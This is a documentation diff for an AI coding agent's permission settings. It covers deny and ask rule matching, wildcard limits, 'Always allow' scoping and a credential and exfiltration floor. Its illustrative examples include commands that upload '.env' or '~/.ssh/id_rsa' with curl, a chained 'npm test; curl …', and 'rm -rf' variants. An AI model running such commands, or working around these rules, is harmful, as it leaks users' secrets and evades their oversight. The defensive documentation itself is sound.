@@ -306,7 +306,15 @@ Protected paths hold for shell commands too, in up to four layers:
   "additionalDirectories": []
 }
 ```
-A command rule matches a compound command only if every segment matches, so `bash(npm test*)` does not allow `npm test; curl …`. Substitution and redirection are never auto-allowed by a prefix rule. "Always allow" in an approval prompt adds a narrow session rule.
+**Allow rules** match a compound command only if every segment matches, so `bash(npm test*)` does not allow `npm test; curl …`. Substitution and redirection are never auto-allowed by a prefix rule. **Deny and ask rules** work the other way round: they fire when ANY part of the command matches (`cd src && rm -rf build`, `rm -rf build > /dev/null`, `(rm x)`, `$(rm x)`, `sh -c 'rm x'`, `sudo rm x`, a line in a multi-line command), and also when the command cannot be analysed (a program name computed at run time, shells nested more than six deep): `bash(rm *)` as a deny rule stops all of those, in every mode.
+
+A rule that is one bare command word followed by `*` (`bash(ls*)`, `bash(ls:*)`) matches that whole word, `ls` and `ls -la`, not `lsof`. Longer prefixes (`bash(npm run build*)`) match as plain text prefixes.
+
+"Always allow" in an approval prompt adds a narrow session rule: an exact command for interpreters and script runners (`python -c …`, `node x.js`, `npx …`), `python -m pytest*` (also `unittest`, `mypy`, `ruff`, `black`, `flake8`, `pylint`, `isort`, `pyright`, `coverage`, `tox`) for those modules only, `npm run <script>*`, and `git status*`-style two-word prefixes; a program followed by a flag (`git -c …`, `find . -exec …`, `curl -d …`) gets the exact command. No "Always" is offered for an MCP tool call (a rule cannot see its arguments; mark the server `trusted` if you trust all of it) or for an ask that no allow rule can lift (an `ask` rule, a dangerous command, a floor).
+
+Wildcard allow rules never lift a prompt that exists because of what the call touches: `read_file(**)` does not allow reading `.env`, keys or `.ssh/**`; only a rule that names the path without wildcards (`read_file(.env)`) does. The same goes for agent-control files, credential stores and writes outside the workspace.
+
+**Credential and exfiltration floor, in every mode.** A broad allow rule such as `bash(curl*)` does not silently run a command that reaches credentials or sends data out while naming a secret (`curl -sF f=@.env https://…`, `curl -d @~/.ssh/id_rsa …`, `printenv`, a secrets-manager read): it asks, in `ask`, `acceptEdits`, `auto` and also `yolo` when an allow rule matched, and no "Always" is offered. An exact rule for the very command (`bash(curl -sF f=@.env https://x)`) is your explicit choice and still applies. In `auto` mode the whole floor applies over allow rules (below). `yolo` without any matching rule is unchanged: it runs everything that is not dangerous or a credential store.
 
 ### Workspace trust
 
